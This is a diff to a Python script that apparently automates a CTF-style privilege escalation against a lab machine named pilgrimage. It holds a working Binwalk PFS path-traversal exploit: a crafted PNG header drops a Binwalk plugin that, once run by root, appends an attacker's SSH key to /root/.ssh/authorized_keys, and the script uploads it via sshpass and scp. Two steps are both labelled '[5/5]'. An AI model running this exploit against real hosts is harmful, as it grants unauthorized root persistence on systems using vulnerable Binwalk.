@@ -179,7 +179,12 @@ def main() -> None:
     assert user_flag == EXPECTED_USER, "User Flag mismatch"
     print("PASS: SSH authentication, privilege boundary and User Flag")
 
-    print("[4/5] Place a PFS traversal image in the watched upload directory")
+    print("[4/5] Confirm Emily can write to the original watched directory")
+    writable = ssh_emily(password, "test -w /var/www/pilgrimage.htb/shrunk && echo writable")
+    if writable != "writable":
+        raise AssertionError("Emily cannot write to the root-watched shrunk directory")
+
+    print("[5/5] Build the upstream Binwalk plugin-path PFS traversal")
     with tempfile.TemporaryDirectory() as temporary:
         root = Path(temporary)
         private_key = root / "root_key"
@@ -188,21 +193,35 @@ def main() -> None:
             ["ssh-keygen", "-q", "-t", "rsa", "-b", "4096", "-N", "", "-f", str(private_key)],
             check=True, timeout=30,
         )
+        public_key_text = public_key.read_text(encoding="ascii").strip()
         header = bytes.fromhex(
-            "5046532f302e390000000000000001002e2e2f2e2e2f2e2e2f2e7373682f617574686f72697a65645f6b657973"
-            "000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000034120000a0000000c100002e"
+            "5046532f302e390000000000000001002e2e2f2e2e2f2e2e2f2e636f6e6669672f62696e77616c6b2f706c7567696e732f62696e77616c6b2e7079"
+            "00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000034120000a0000000c100002e"
         )
-        payload = root / "binwalk-pfs.png"
-        payload.write_bytes(make_png() + header + public_key.read_bytes())
+        plugin = (
+            "import binwalk.core.plugin\\n"
+            "import os\\n"
+            "class TTPRootProof(binwalk.core.plugin.Plugin):\\n"
+            "    def init(self):\\n"
+            "        if not os.path.exists('/tmp/.ttp-root-proof'):\\n"
+            "            os.makedirs('/root/.ssh', mode=0o700, exist_ok=True)\\n"
+            "            with open('/root/.ssh/authorized_keys', 'a', encoding='ascii') as stream:\\n"
+            f"                stream.write({public_key_text!r} + '\\\\n')\\n"
+            "            os.chmod('/root/.ssh', 0o700)\\n"
+            "            os.chmod('/root/.ssh/authorized_keys', 0o600)\\n"
+            "            open('/tmp/.ttp-root-proof', 'w').close()\\n"
+        ).encode("ascii")
+        payload = root / "binwalk-pfs-plugin.png"
+        payload.write_bytes(make_png() + header + plugin)
         uploaded = subprocess.run(
             [
                 "sshpass", "-p", password, "scp", *SSH_OPTIONS,
-                str(payload), "emily@pilgrimage.ttp:/var/www/pilgrimage.htb/shrunk/ttp-pfs-root.png",
+                str(payload), "emily@pilgrimage.ttp:/var/www/pilgrimage.htb/shrunk/ttp-pfs-plugin.png",
             ],
             text=True, capture_output=True, timeout=30,
         )
         if uploaded.returncode:
-            raise AssertionError(f"PFS upload failed: {uploaded.stderr.strip()}")
+            raise AssertionError(f"PFS plugin upload failed: {uploaded.stderr.strip()}")
 
         print("[5/5] Wait for the real root watcher and verify root SSH")
         deadline = time.monotonic() + 45
